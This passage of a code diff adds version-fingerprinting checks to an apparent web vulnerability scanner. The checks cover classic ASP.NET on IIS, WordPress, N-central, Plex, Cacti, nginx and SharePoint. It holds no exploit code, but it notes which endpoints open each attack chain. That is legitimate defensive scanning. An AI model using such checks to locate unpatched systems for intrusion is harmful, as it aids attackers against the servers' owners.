+        fp["envoy"] = server or "x-envoy header"
+
+    # Ruby / Rails
+    ruby = []
+    m = re.search(r'WEBrick/[\d.]+ \(Ruby/(\d+\.\d+\.\d+)', server)
+    if m:
+        fp["ruby_version"] = m.group(1)
+        ruby.append(f"WEBrick reports Ruby {m.group(1)}")
+    if re.search(r'\b(Puma|Phusion[_ ]Passenger|thin|Unicorn|Falcon)\b', f"{server} {powered}", re.I):
+        ruby.append(f"Server: {server or powered}")
+    if "x-runtime" in H:
+        ruby.append("X-Runtime header (Rack)")
+    if re.search(r'<meta[^>]+name=["\']csrf-param["\'][^>]+content=["\']authenticity_token', body):
+        ruby.append("Rails csrf-param meta")
+        fp["rails"] = True
+    if ruby:
+        fp["ruby"] = ruby
+    if "/rails/active_storage/" in body:
+        fp["active_storage"] = True
+        fp["rails"] = True
+    if re.search(r'id=["\']mastodon["\']|content=["\']Mastodon["\']|mastodon', body, re.I):
+        fp["mastodon_hint"] = True
+    if re.search(r'gon\.gitlab_url|content=["\']GitLab["\']', body):
+        fp["gitlab"] = True
+    m = re.search(r'<meta[^>]+name=["\']generator["\'][^>]+content=["\']Discourse\s+([\d.]+)', body)
+    if m:
+        fp["discourse"] = m.group(1)
+
+    # Java
+    java = []
+    if re.search(r'JSESSIONID=', cookies):
+        java.append("JSESSIONID cookie")
+    if re.search(r'Apache-Coyote|Jetty|WildFly|JBoss|GlassFish|WebLogic|Tomcat|Undertow',
+                 f"{server} {powered}", re.I):
+        java.append(f"Server: {server or powered}")
+    if re.search(r'\b(Servlet|JSP|JSF)/', powered):
+        java.append(f"X-Powered-By: {powered}")
+    if java:
+        fp["java"] = java
+    if re.search(r'plex', body, re.I):
+        fp["plex_hint"] = True
+    return fp
+
+
+# ── NemesIIS (CVE-2026-142748) ────────────────────────────────────────
+# Pre-auth RCE in classic ASP.NET on .NET Framework, served by IIS. CVSS 9.8,
+# exploited in the wild, fixed on 2026-12-08 and added to CISA KEV on
+# 2026-12-09. ASP.NET Core / .NET 5+ is not affected. There is no safe public
+# detection, so Kumo does what the outside allows: confirm classic ASP.NET and,
+# when the server's error page gives it away (a missing .aspx answered with the
+# default "Server Error" page), read the exact System.Web build and compare it
+# with the fixed builds.
+_NEMESIIS_FIXED = [
+    # (major, minor, build range lo, hi, fixed build, label)
+    (4, 8, 4000, 4999, 4813, ".NET Framework 4.8 (fixed in 4.8.4813.0)"),
+    (4, 8, 9000, 9999, 9366, ".NET Framework 4.8.1 (fixed in 4.8.9366.0)"),
+    (4, 8, 10000, 10999, 10011, ".NET Framework 4.8.1 on Windows 11 26H2 (fixed in 4.8.10011.0)"),
+    (4, 7, 0, 99999, 4152, ".NET Framework 4.6.2 to 4.7.2 (fixed in 4.7.4152.0)"),
+]
+
+
+def _nemesiis_eval(aspnet_version):
+    """
+    Map an ASP.NET (System.Web) build to vulnerable / patched / verify.
+    Returns (status, detail).
+    """
+    t = _v4(aspnet_version)
+    if not t:
+        return "verify", "Couldn't read the ASP.NET build."
+    if t[:2] == (2, 0):
+        build = t[3]
+        if build < 8990:
+            return "vulnerable", (f"ASP.NET {aspnet_version} (.NET Framework 3.5) is older than every "
+                                  f"fixed build (2.0.50727.8990 / 9077 / 9192, depending on Windows).")
+        if build < 9192:
+            return "verify", (f"ASP.NET {aspnet_version} (.NET Framework 3.5): the fixed build depends on "
+                              f"the Windows version (8990, 9077 or 9192). Check the December 2026 update.")
+        return "patched", f"ASP.NET {aspnet_version} is at or above the newest 3.5 fixed build."
+    for major, minor, lo, hi, fixed, label in _NEMESIIS_FIXED:
+        if t[0] == major and t[1] == minor and lo <= t[2] <= hi:
+            if t[2] < fixed:
+                return "vulnerable", f"ASP.NET {aspnet_version} is below the fix for {label}."
+            return "patched", f"ASP.NET {aspnet_version} carries the fix for {label}."
+    if t[0] == 4 and t[1] < 7:
+        return "vulnerable", (f"ASP.NET {aspnet_version} is a .NET Framework 4.6.1 or older build, "
+                              f"which is out of support and gets no fix. Move to 4.8 or 4.8.1.")
+    return "verify", f"ASP.NET {aspnet_version}: build not in the known fixed list."
+
+
+def _aspnet_error_probe(domain):
+    """
+    Ask for a .aspx page that cannot exist. Classic ASP.NET answers in one of
+    two recognisable ways: the default error page ("Server Error in '/'
+    Application", with a "Version Information" footer that names the exact
+    ASP.NET build), or a customErrors redirect carrying ?aspxerrorpath=. IIS
+    without ASP.NET answers with its own static 404. Nothing else is sent.
+    """
+    import uuid as _uuid
+    path = f"/kumo-{_uuid.uuid4().hex[:10]}.aspx"
+    r = _2s_get(domain, path, timeout=8, allow_redirects=False)
+    out = {"path": path, "classic": False, "aspnet_version": None, "clr": None, "evidence": None}
+    if r is None:
+        return out
+    loc = r.headers.get("Location", "") or ""
+    if "aspxerrorpath=" in loc.lower():
+        out.update(classic=True, evidence=f"customErrors redirect ({loc[:80]})")
+        return out
+    txt = _2s_text(r, 120000)
+    m = re.search(r'ASP\.NET Version:\s*([\d.]+)', txt)
+    if m:
+        out.update(classic=True, aspnet_version=m.group(1), evidence="default ASP.NET error page")
+        c = re.search(r'Microsoft \.NET Framework Version:\s*([\d.]+)', txt)
+        if c:
+            out["clr"] = c.group(1)
+        return out
+    if re.search(r"Server Error in '/[^']*' Application", txt):
+        out.update(classic=True, evidence="ASP.NET error page (version hidden)")
+    return out
+
+
+# ── WordPress core: five 2Shell entries ───────────────────────────────
+# Each security release bumps every supported branch by one. The 6.8 branch
+# fix for Comment2Shell and Click2Shell (released 2026-09-17) is not named in
+# the advisories; 6.8.9 follows from that pattern (6.8.7 on 2026-08-06, 6.8.8
+# on 2026-08-12), and the finding says it is inferred.
+_WP_TWO_SHELL = [
+    {"entry": "xss2shell", "name": "XSS2Shell: WordPress login-screen XSS to RCE (CVE-2026-64638)",
+     "cve": "CVE-2026-64638", "severity": "high", "min": "4.7", "max": "7.0.2",
+     "fixed": {"7.0": "7.0.3", "6.9": "6.9.6", "6.8": "6.8.7", "4.7": "4.7.34"}, "date": "2026-08-06",
+     "how": ("The login-screen XSS needs no account; code execution needs a logged-in administrator to "
+             "open the attacker's page. Public PoC; Imperva saw automated activity on 11,000+ sites.")},
+    {"entry": "upload2shell", "name": "Upload2Shell: WordPress + Ghostscript upload RCE (CVE-2026-65640)",
+     "cve": "CVE-2026-65640", "severity": "medium", "min": "4.7", "max": "7.0.3",
+     "fixed": {"7.0": "7.0.4", "6.9": "6.9.7", "6.8": "6.8.8", "4.7": "4.7.35"}, "date": "2026-08-12",
+     "how": ("Needs an account that can upload (Author or higher) and a server that runs Imagick with "
+             "Ghostscript older than 10.08.0 (CVE-2026-125396). Check the Ghostscript package too.")},
+    {"entry": "comment2shell", "name": "Comment2Shell: WordPress comment XSS to RCE (CVE-2026-93485)",
+     "cve": "CVE-2026-93485", "severity": "high", "min": "4.7", "max": "7.1.0",
+     "fixed": {"7.1": "7.1.1", "7.0": "7.0.5", "6.9": "6.9.8", "6.8": "6.8.9", "4.7": "4.7.36"},
+     "inferred": {"6.8"}, "date": "2026-09-17",
+     "how": ("A guest comment runs script when an administrator views it, on block themes or classic "
+             "themes that render blocks. Public PoC.")},
+    {"entry": "click2shell", "name": "Click2Shell: WordPress theme-preview chain (GHSA-5qf7-2r5p-ppj8)",
+     "cve": None, "ghsa": "GHSA-5qf7-2r5p-ppj8", "severity": "medium", "min": "4.8", "max": "7.1.0",
+     "fixed": {"7.1": "7.1.1", "7.0": "7.0.5", "6.9": "6.9.8", "6.8": "6.8.9", "4.8": "4.8.31"},
+     "inferred": {"6.8"}, "date": "2026-09-17",
+     "how": ("An administrator has to open a crafted link; code execution comes from a vulnerable "
+             "catalog theme (Mobile Repair Zone 2.5.4 and 40+ others). Public PoC.")},
+]
+
+
+def _wp_two_shell_checks(version, findings, coverage=None):
+    """WordPress core 2Shell entries, by version. Adds findings; fills coverage."""
+    cov = coverage if coverage is not None else {}
+    if not version or _vcmp(version, "4.0") is None:
+        return
+    v = version
+    branch = ".".join(v.split(".")[:2])
+
+    # WP2Shell keeps its existing, lab-tested logic
+    before = len(findings)
+    _wordpress_kev_checks(v, findings)
+    for f in findings[before:]:
+        f.setdefault("entry", "wp2shell")
+    cov["wp2shell"] = ("vulnerable", f"WordPress {v}") if len(findings) > before else \
+        ("not_vulnerable", f"WordPress {v} is outside 6.8.0-6.8.5 / 6.9.0-6.9.4 / 7.0.0-7.0.1")
+
+    for e in _WP_TWO_SHELL:
+        in_range = _vcmp(v, e["min"]) >= 0 and _vcmp(v, e["max"]) <= 0
+        fixed = e["fixed"].get(branch)
+        if not in_range and not (fixed and _vcmp(v, fixed) < 0 and _vcmp(v, e["min"]) >= 0):
+            cov[e["entry"]] = ("not_vulnerable", f"WordPress {v} is outside {e['min']}-{e['max']}")
+            continue
+        ref = e.get("cve") or e.get("ghsa")
+        if fixed:
+            if _vcmp(v, fixed) >= 0:
+                cov[e["entry"]] = ("not_vulnerable", f"WordPress {v} carries the fix ({fixed})")
+                continue
+            note = (" (6.8 branch fix inferred from WordPress's one-release-per-branch pattern)"
+                    if branch in e.get("inferred", ()) else "")
+            f = {"name": e["name"], "severity": e["severity"], "path": "/", "entry": e["entry"],
+                 "detail": (f"WordPress {v} is affected. Fixed in {fixed} on this branch{note}; "
+                            f"newest: 7.1.5 / 7.0.9 / 6.9.12 / 6.8.13. {e['how']}"),
+                 "confidence": "version-inference"}
+            cov[e["entry"]] = ("vulnerable", f"WordPress {v} < {fixed}")
+        else:
+            sev = {"high": "medium", "medium": "low"}.get(e["severity"], "low")
+            f = {"name": e["name"], "severity": sev, "path": "/", "entry": e["entry"],
+                 "detail": (f"WordPress {v} is in the affected range ({e['min']}-{e['max']}). Its "
+                            f"branch got a security release on {e['date']}; the version shown "
+                            f"predates or equals it, so confirm the branch release is installed. "
+                            f"{e['how']}"),
+                 "confidence": "version-inference"}
+            cov[e["entry"]] = ("verify", f"WordPress {v}: branch {branch} fix number not published")
+        if ref and ref.startswith("CVE-"):
+            f["cve"] = ref
+        elif ref:
+            f["advisory"] = ref
+        findings.append(f)
+
+
+# ── N-able N-central: Able2Shell and 4EverAble2Shell ──────────────────
+def _ncentral_check(domain):
+    """
+    The login page states the console build (ncentralVersion). HF2
+    (2026.4.1.26) fixes Able2Shell; HF3 (2026.4.1.39) removes the Legacy API
+    that 4EverAble2Shell goes through; HF4 (2026.4.1.40) replaces both.
+    The Legacy API endpoints are fetched for their WSDL only.
+    """
+    out = {"detected": False, "version": None, "legacy_api": []}
+    r = _2s_get(domain, "/login", timeout=8)
+    txt = _2s_text(r, 200000)
+    m = re.search(r"ncentralVersion[\"']?\s*[:=]\s*[\"']?(\d+(?:\.\d+)+)", txt)
+    if m:
+        out.update(detected=True, version=m.group(1))
+    elif re.search(r"<title>[^<]*N-central", txt, re.I) or "N-able N-central" in txt:
+        out["detected"] = True
+    if not out["detected"]:
+        return out
+    for path in ("/dms2/services2/ServerEI2?wsdl", "/dms/services/ServerEI?wsdl"):
+        rr = _2s_get(domain, path, timeout=8)
+        t = _2s_text(rr, 50000)
+        if rr is not None and rr.status_code == 200 and "definitions" in t and "ServerEI" in t:
+            out["legacy_api"].append(path.split("?")[0])
+    return out
+
+
+# ── Plex Media Server: Plex2Shell ──────────────────────────────────────
+def _plex_check(domain, hint=False):
+    """/identity is unauthenticated and states the server version."""
+    targets = [(32400, "http"), (32400, "https")]
+    if hint or domain.split(".")[0].lower().startswith("plex"):
+        targets += [(None, "https"), (None, "http")]
+    for port, scheme in targets:
+        r = _2s_get(domain, "/identity", timeout=5, port=port, scheme=scheme)
+        txt = _2s_text(r, 5000)
+        m = re.search(r'<MediaContainer\b[^>]*\bmachineIdentifier="[^"]+"[^>]*\bversion="([^"]+)"', txt) or \
+            re.search(r'<MediaContainer\b[^>]*\bversion="([^"]+)"[^>]*\bmachineIdentifier="', txt)
+        if m:
+            where = f"{scheme}://{domain.split(':')[0] + ':' + str(port) if port else domain}/identity"
+            return {"version": m.group(1), "url": where}
+    return None
+
+
+# ── Cacti: 4HTTP2Shell ─────────────────────────────────────────────────
+_CACTI_VERSION_RE = re.compile(r'Version\s+(\d+\.\d+\.\d+(?:\.\d+)?)\s*\|\s*\(c\)\s*\d{4}', re.I)
+
+
+def _cacti_check(domain, home_text=""):
+    """
+    The login page footer states the version. With the guest account on,
+    graph_view.php answers without a login form: that is the unauthenticated
+    entry point of the chain.
+    """
+    bases = ["/cacti/", "/"]
+    for base in bases:
+        txt = home_text if base == "/" and home_text else _2s_text(_2s_get(domain, base, timeout=8), 200000)
+        if not re.search(r'Login to Cacti|The Cacti Group|cactiLogin|name=["\']login_password', txt):
+            continue
+        if "Cacti" not in txt:
+            continue
+        m = _CACTI_VERSION_RE.search(txt)
+        out = {"base": base, "version": m.group(1) if m else None, "guest": False}
+        g = _2s_get(domain, base + "graph_view.php", timeout=8, allow_redirects=False)
+        gt = _2s_text(g, 200000)
+        if g is not None and g.status_code == 200 and "Cacti" in gt and \
+                "login_password" not in gt and re.search(r'graph_view\.php\?action=|id=["\']graphs', gt):
+            out["guest"] = True
+        return out
+    return None
+
+
+# ── Mastodon: Ruby2Shell ───────────────────────────────────────────────
+def _mastodon_version(domain):
+    r = _2s_get(domain, "/api/v1/instance", timeout=8)
+    if r is None or r.status_code != 200:
+        return None
+    try:
+        j = r.json()
+    except Exception:
+        return None
+    if isinstance(j, dict) and j.get("uri") and isinstance(j.get("version"), str):
+        return j["version"]
+    return None
+
+
+def _ruby_eval(v):
+    """Ruby2Shell: fixed in 3.3.14, 3.4.13, 4.0.10; 2.4-3.2 are end of life."""
+    if _vcmp(v, "2.4.0") is None or _vcmp(v, "2.4.0") < 0:
+        return None
+    fixed = {"3.3": "3.3.14", "3.4": "3.4.13", "4.0": "4.0.10"}
+    br = ".".join(v.split(".")[:2])
+    if br in fixed:
+        return f"below {fixed[br]}" if _vcmp(v, fixed[br]) < 0 else None
+    if _vcmp(v, "3.3.0") < 0:
+        return "an end-of-life branch (2.4 to 3.2) with no upstream fix"
+    return None
+
+
+# ── SharePoint: ToolShell ──────────────────────────────────────────────
+_TOOLSHELL_FIXED = {"2016": (5513, 1001, "16.0.5513.1001 (KB5002760)"),
+                    "2019": (10417, 20037, "16.0.10417.20037 (KB5002754)"),
+                    "SE": (18526, 20508, "16.0.18526.20508 (KB5002768)")}
+
+
+def _toolshell_eval(raw):
+    """
+    The MicrosoftSharePointTeamServices header (or _vti_pvt/service.cnf)
+    gives the farm build, e.g. 16.0.0.10417. Returns (status, product, detail).
+    """
+    t = _v4(raw)
+    if not t:
+        return "verify", "SharePoint", f"Unreadable build: {raw}"
+    if t[0] in (14, 15):
+        prod = "SharePoint 2010" if t[0] == 14 else "SharePoint 2013"
+        return "vulnerable", prod, (f"{prod} (build {raw}) is out of support and gets no security "
+                                    f"updates, ToolShell included. Take it off the internet.")
+    if t[0] != 16:
+        return "verify", "SharePoint", f"Unexpected build {raw}"
+    build, minor = (t[3], None) if t[2] == 0 else (t[2], t[3])
+    prod = "2016" if build < 10000 else ("2019" if build < 14000 else "SE")
+    fb, fminor, label = _TOOLSHELL_FIXED[prod]
+    name = f"SharePoint {'Subscription Edition' if prod == 'SE' else prod}"
+    if build < fb:
+        return "vulnerable", name, f"{name} build {raw} is older than the ToolShell fix {label}."
+    if build == fb and (minor is None or minor < fminor):
+        return "verify", name, (f"{name} build {raw} is on the fix's base build; the header doesn't show "
+                                f"the update level. Confirm {label} or later.")
+    return "patched", name, f"{name} build {raw} is at or past {label}."
+
+
+def _iis_december_checks(domain):
+    """
+    NemesIIS (CVE-2026-142748) and iis2bleed (CVE-2026-145705), both fixed by
+    the 2026-12-08 Windows / .NET Framework update. Part of the vuln scanner.
+
+    NemesIIS reads the exact ASP.NET build from the default error page when the
+    server shows it, otherwise reports the classic ASP.NET fingerprint as
+    "verify". ASP.NET Core / .NET 5+ is not affected.
+    """
+    home = _2s_get(domain, "/")
+    if home is None:
+        return []
+    fp = _2shell_fingerprint(home)
+    base = re.match(r"^https?://[^/]+", getattr(home, "url", "") or "")
+    base = base.group(0) if base else f"https://{domain}"
+    findings = []
+
+    def add(rule_id, name, severity, description, cve, path="/", confidence="version-inference"):
+        findings.append({"name": name, "severity": severity, "path": path, "url": base + path,
+                         "description": description, "source": "recent_cve", "cve": cve,
+                         "rule_id": rule_id, "confidence": confidence})
+
+    ax = {}
+    if any(k in fp for k in ("iis", "httpapi", "aspnet_classic", "powered_aspnet")):
+        try:
+            ax = _aspnet_error_probe(domain) or {}
+        except Exception:
+            ax = {}
+    classic = list(fp.get("aspnet_classic") or [])
+    if ax.get("classic"):
+        classic.append(ax.get("evidence"))
+    iis = fp.get("iis")
+    if classic and fp.get("aspnet_core") and not ax.get("classic") and not fp.get("clr"):
+        classic = []          # an ASP.NET Core app that happens to use .aspx-looking links
+    if classic:
+        av = ax.get("aspnet_version")
+        status, why = _nemesiis_eval(av) if av else ("verify", "The ASP.NET build isn't visible.")
+        sig = "; ".join(dict.fromkeys(x for x in classic if x))
+        if status == "vulnerable":
+            add("nemesiis", "NemesIIS: classic ASP.NET build predates the December 2026 fix (CVE-2026-142748)",
+                "critical", (f"{why} Classic ASP.NET on IIS{' ' + iis if iis else ''} ({sig}). NemesIIS is a "
+                             f"pre-auth RCE (CVSS 9.8), exploited in the wild and on CISA KEV since 2026-12-09. "
+                             f"Install the 2026-12-08 .NET Framework update and recycle the app pools."),
+                "CVE-2026-142748", path=ax.get("path") or "/")
+        elif status == "verify":
+            add("nemesiis", "NemesIIS: classic ASP.NET on IIS, December 2026 patch must be verified",
+                "high", (f"Classic ASP.NET is running ({sig}). {why} NemesIIS (CVE-2026-142748) is a pre-auth "
+                         f"RCE in ASP.NET on .NET Framework, exploited in the wild, CISA KEV 2026-12-09. Fixed "
+                         f"builds: 4.8 → 4.8.4813.0, 4.8.1 → 4.8.9366.0, 4.6.2-4.7.2 → 4.7.4152.0, 3.5 → "
+                         f"2.0.50727.8990/9077/9192. ASP.NET Core / .NET 5+ is not affected."),
+                "CVE-2026-142748", confidence="fingerprint")
+    elif (iis or fp.get("powered_aspnet")) and not fp.get("aspnet_core"):
+        add("nemesiis", "IIS detected: check for classic ASP.NET apps (NemesIIS)", "info",
+            (f"IIS{' ' + iis if iis else ''} answered, but no classic ASP.NET signal was seen on the "
+             f"homepage. Any classic ASP.NET app on this server needs the 2026-12-08 .NET Framework "
+             f"update (CVE-2026-142748, CISA KEV)."), "CVE-2026-142748", confidence="fingerprint")
+    if iis or fp.get("httpapi"):
+        add("iis2bleed", "iis2bleed: HTTP.sys out-of-bounds read (CVE-2026-145705)", "low",
+            ("This server answers through HTTP.sys (IIS or HTTPAPI). CVE-2026-145705 (CVSS 7.5) was fixed in "
+             "the same 2026-12-08 Windows update; confirm it is installed."),
+            "CVE-2026-145705", confidence="fingerprint")
+    return findings
+
+
+def scan_2shell(domain):
+    """
+    Check the target for the 2Shell family (2025-2026).
+
+    Returns {findings, coverage, stack, severity_counts, ...}. coverage has one
+    row per catalog entry with status vulnerable / verify / not_vulnerable /
+    not_detected / not_remote, so a reader can see what was and wasn't tested.
+    """
+    if not HAS_REQUESTS:
+        return {"error": "requests required"}
+    home = _2s_get(domain, "/")
+    home_text = _2s_text(home)
+    base_sigs = _catchall_baseline(domain)
+    brand = _site_brand(domain, home)
+    fp = _2shell_fingerprint(home)
+    findings, cov = [], {}
+
+    def add(entry, name, severity, detail, cve=None, path="/", confidence="version-inference", **extra):
+        f = {"name": name, "severity": severity, "path": path, "detail": detail,
+             "entry": entry, "confidence": confidence}
+        if cve:
+            f["cve"] = cve
+        f.update(extra)
+        findings.append(f)
+        return f
+
+    # Independent probes, in parallel
+    jobs = {
+        "rules": lambda: _run_vuln_rules(domain, base_sigs, brand=brand, rules=_two_shell_rules()),
+        "ncentral": lambda: _ncentral_check(domain),
+        "plex": lambda: _plex_check(domain, fp.get("plex_hint")),
+        "cacti": lambda: _cacti_check(domain, home_text),
+        "cms": lambda: _once(("2shell-cms", domain), lambda: _cms_detect(domain, home=home, base_sigs=base_sigs)),
+    }
+    if fp.get("mastodon_hint"):
+        jobs["mastodon"] = lambda: _mastodon_version(domain)
+    if fp.get("sharepoint_hint") and not fp.get("sharepoint"):
+        jobs["spcnf"] = lambda: _2s_text(_2s_get(domain, "/_vti_pvt/service.cnf", timeout=8), 5000)
+    if fp.get("nginx") or fp.get("openresty"):
+        jobs["h2"] = lambda: _supports_alpn(domain, 443, "h2")
+    res = {}
+    with concurrent.futures.ThreadPoolExecutor(max_workers=8) as ex:
+        futs = {ex.submit(fn): k for k, fn in jobs.items()}
+        for fu in concurrent.futures.as_completed(futs):
+            try:
+                res[futs[fu]] = fu.result()
+            except Exception as e:
+                res[futs[fu]] = None
+                cov.setdefault(f"_error_{futs[fu]}", str(e)[:120])
+
+    # ── rule-engine checks: React2Shell, NGINX2Root, vBulletin2Shell, PHP2Shell
+    rule_hits = {f["rule_id"]: f for f in (res.get("rules") or [])}
+    _entry_of = {"react2shell-rsc-flight": "react2shell", "nginx2root-http2": "nginx2shell",
+                 "vbulletin2shell-old": "vbulletin2shell", "vbulletin2shell-patchlevel": "vbulletin2shell",
+                 "php2shell-unpatched-php": "php2shell"}
+    for rid, f in rule_hits.items():
+        f = dict(f)
+        f["entry"] = _entry_of.get(rid, rid)
+        f["detail"] = f.pop("description", "")
+        if rid == "php2shell-unpatched-php":
+            f["cve"] = "CVE-2026-109618"
+        findings.append(f)
+        cov[f["entry"]] = ("vulnerable" if f["severity"] in ("critical", "high") else "verify",
+                           f["name"])
+
+    if "react2shell" not in cov:
+        cov["react2shell"] = ("not_vulnerable", "The RSC probe got a patched or non-RSC answer.") \
+            if fp.get("next") or fp.get("node") else ("not_detected", "No React Server Components seen.")
+    if "php2shell" not in cov:
+        cov["php2shell"] = ("not_vulnerable", f"PHP {fp['php']} carries the fix") if fp.get("php") \
+            else ("not_detected", "No PHP version advertised.")
+    if "vbulletin2shell" not in cov:
+        cov["vbulletin2shell"] = ("not_detected", "No vBulletin generator tag.")
+
+    # ── NGINX2Shell beyond the HTTP/2 rule
+    if "nginx2shell" not in cov:
+        nv, orv = fp.get("nginx"), fp.get("openresty")
+        if nv and _vcmp(nv, "0.5.33") >= 0 and _vcmp(nv, "1.31.8") <= 0 and not (
+                (nv.startswith("1.30.") and _vcmp(nv, "1.30.7") >= 0)):
+            add("nginx2shell", "NGINX2Shell: nginx version in the affected range (config dependent)",
+                "medium", (f"nginx {nv} predates the 1.30.7 / 1.31.9 fixes. HTTP/2 isn't negotiated, so the "
+                           f"headline CVE-2026-123007 doesn't apply, but CVE-2026-123634, CVE-2026-121810 and "
+                           f"CVE-2026-113425 depend on HTTP/3, resolver and mail-proxy settings. Debian, Ubuntu "
+                           f"and RHEL backport fixes without changing the version: check the package."),
+                cve="CVE-2026-123634")
+            cov["nginx2shell"] = ("verify", f"nginx {nv}, no HTTP/2")
+        elif orv and _v4lt(orv, "1.31.9.1"):
+            h2 = res.get("h2")
+            add("nginx2shell", f"NGINX2Shell: OpenResty {orv} predates 1.31.9.1",
+                "high" if h2 else "medium",
+                (f"OpenResty {orv} bundles an affected nginx core; 1.31.9.1 (2026-11-23) carries the fixes. "
+                 f"HTTP/2 is {'on, so CVE-2026-123007 applies' if h2 else 'off; the other CVEs depend on config'}."),
+                cve="CVE-2026-123007")
+            cov["nginx2shell"] = ("vulnerable" if h2 else "verify", f"OpenResty {orv}")
+        elif nv or orv:
+            cov["nginx2shell"] = ("not_vulnerable", f"{'nginx ' + nv if nv else 'OpenResty ' + orv} carries the fix")
+        else:
+            cov["nginx2shell"] = ("not_detected", "No nginx version advertised.")
+
+    # ── WordPress family
+    det = res.get("cms") or {}
+    wp_entries = ("wp2shell", "xss2shell", "upload2shell", "comment2shell", "click2shell")
+    if det.get("cms") == "wordpress":
+        ver = _once(("2shell-wpver", domain),
+                    lambda: _cms_version(domain, "wordpress", home=home, base_sigs=base_sigs))
+        v = (ver or {}).get("version")
+        if v:
+            _wp_two_shell_checks(v, findings, cov)
+        else:
+            for e in wp_entries:
+                cov[e] = ("verify", "WordPress detected, version hidden")
+            add("wp2shell", "WordPress detected, version hidden: check the 2Shell releases", "info",
+                ("WordPress is running but doesn't show its version. WP2Shell (KEV), XSS2Shell, "
+                 "Upload2Shell, Comment2Shell and Click2Shell are all fixed in 7.1.1 / 7.0.5 / 6.9.8 or later; "
+                 "newest are 7.1.5 / 7.0.9 / 6.9.12 / 6.8.13."), confidence="fingerprint")
+    else:
+        for e in wp_entries:
+            cov.setdefault(e, ("not_detected", "No WordPress."))
+    cov.setdefault("upload2shell", ("not_detected", "No WordPress."))
+
+    # ── N-central
+    nc = res.get("ncentral") or {}
+    if nc.get("detected"):
+        v, legacy = nc.get("version"), nc.get("legacy_api") or []
+        stale = " A patched server can keep showing an old number; confirm against N-able's guidance."
+        if v:
+            if _v4lt(v, "2026.4.1.26"):
+                add("able2shell", f"Able2Shell: N-central {v} predates 2026.4 HF2", "critical",
+                    f"N-central {v} is affected by the Able2Shell chain (public PoC). Install HF4 "
+                    f"(2026.4.1.40); agents and probes need the same build.{stale}",
+                    cve="CVE-2026-125883", path="/login")
+                cov["able2shell"] = ("vulnerable", f"N-central {v}")
+            else:
+                cov["able2shell"] = ("not_vulnerable", f"N-central {v}")
+            if _v4lt(v, "2026.4.1.39"):
+                add("4everable2shell", f"4EverAble2Shell: N-central {v} still has the Legacy API",
+                    "critical" if legacy else "high",
+                    (f"N-central before HF3 (2026.4.1.39) keeps the Legacy API, the entry point of "
+                     f"4EverAble2Shell (Apache Axis CVE-2026-90436, CISA KEV, used to plant miners). "
+                     + (f"Legacy API endpoints answer: {', '.join(legacy)}. " if legacy else
+                        "The Legacy API WSDL didn't answer, so it may be turned off. ")
+                     + f"Install HF4 (2026.4.1.40).{stale}"),
+                    cve="CVE-2026-90436", path=legacy[0] if legacy else "/login")
+                cov["4everable2shell"] = ("vulnerable" if legacy else "verify", f"N-central {v}")
+            else:
+                cov["4everable2shell"] = ("not_vulnerable", f"N-central {v}")
+        else:
+            add("able2shell", "N-central console exposed, version hidden", "high",
+                ("An N-central login page answered but its build isn't visible. Compare the console build "
+                 "with 2026.4.1.40 (HF4)."
+                 + (f" Legacy API endpoints answer: {', '.join(legacy)}, which HF3+ removes." if legacy else "")),
+                cve="CVE-2026-90436" if legacy else None, path="/login", confidence="fingerprint")
+            cov["able2shell"] = ("verify", "N-central, version hidden")
+            cov["4everable2shell"] = ("vulnerable" if legacy else "verify",
+                                      "Legacy API answers" if legacy else "N-central, version hidden")
+    else:
+        cov["able2shell"] = cov["4everable2shell"] = ("not_detected", "No N-central console.")
+
+    # ── Plex
+    px = res.get("plex")
+    if px:
+        v = px["version"]
+        if _v4lt(v, "1.43.3.10861"):
+            add("plex2shell", f"Plex2Shell: Plex Media Server {v.split('-')[0]} predates 1.43.3.10861",
+                "critical", (f"Plex Media Server {v} is affected by the Plex2Shell chain (CISA KEV, widely "
+                             f"exploited for miners and proxies). Update to 1.43.6.11212 or later and keep "
+                             f"port 32400 off the internet if remote access isn't needed."),
+                cve="CVE-2026-96652", path=px["url"])
+            cov["plex2shell"] = ("vulnerable", f"Plex {v}")
+        else:
+            if _v4lt(v, "1.43.6.11212"):
+                add("plex2shell", f"Plex Media Server {v.split('-')[0]}: newer security release available",
+                    "info", "Plex2Shell is fixed in this build; 1.43.6.11212 adds two more security fixes.",
+                    path=px["url"])
+            cov["plex2shell"] = ("not_vulnerable", f"Plex {v}")
+    else:
+        cov["plex2shell"] = ("not_detected", "No Plex /identity on 32400.")
+
+    # ── Cacti
+    ca = res.get("cacti")
+    if ca:
+        v = ca.get("version")
+        affected = v is None or _vcmp(v, "1.2.31") <= 0
+        if ca.get("guest") and affected:
+            add("4http2shell", "4HTTP2Shell: Cacti guest access on, unauthenticated RCE chain", "critical",
+                (f"Cacti {v or '(version hidden)'} serves graph_view.php without a login, the entry point of "
+                 f"the public 4HTTP2Shell chain (exploited since 2026-11-27). Set Guest User to 'No User' and "
+                 f"update to 1.2.32 or apply commit 8910e2a."),
+                path=ca["base"] + "graph_view.php", advisory="GHSA-5x85-g4vc-gq53")
+            cov["4http2shell"] = ("vulnerable", f"Cacti {v or '?'} with guest access")
+        elif v and affected:
+            add("4http2shell", f"4HTTP2Shell: Cacti {v} (needs any login; guest off)", "high",
+                (f"Cacti {v} has the SQL injection behind 4HTTP2Shell for any logged-in user. Guest access is "
+                 f"off, so the unauthenticated path is closed. Update to 1.2.32; a 1.2.31 with commit 8910e2a "
+                 f"applied keeps its version number."), path=ca["base"], advisory="GHSA-5x85-g4vc-gq53")
+            cov["4http2shell"] = ("vulnerable", f"Cacti {v}")
+        elif v:
+            cov["4http2shell"] = ("not_vulnerable", f"Cacti {v}")
+        else:
+            add("4http2shell", "Cacti login exposed, version hidden", "medium",
+                "Confirm Cacti 1.2.32 or the 1.2.31 patch (commit 8910e2a) and keep guest access off.",
+                path=ca["base"], confidence="fingerprint", advisory="GHSA-5x85-g4vc-gq53")
+            cov["4http2shell"] = ("verify", "Cacti, version hidden")
+    else:
+        cov["4http2shell"] = ("not_detected", "No Cacti login.")
+
+    # ── ToolShell
+    sp_raw = fp.get("sharepoint")
+    if not sp_raw and res.get("spcnf"):
+        m = re.search(r'vti_extenderversion:SR\|([\d.]+)', res["spcnf"])
+        sp_raw = m.group(1) if m else None
+    if sp_raw:
+        status, prod, why = _toolshell_eval(sp_raw)
+        if status == "vulnerable":
+            add("toolshell", f"ToolShell: {prod} predates the July 2025 fix (CVE-2025-53770)", "critical",
+                (f"{why} ToolShell is pre-auth RCE, mass-exploited since July 2025 (CISA KEV). Patch, turn on "
+                 f"AMSI in Full Mode and rotate the ASP.NET machine keys, since stolen keys outlive the patch."),
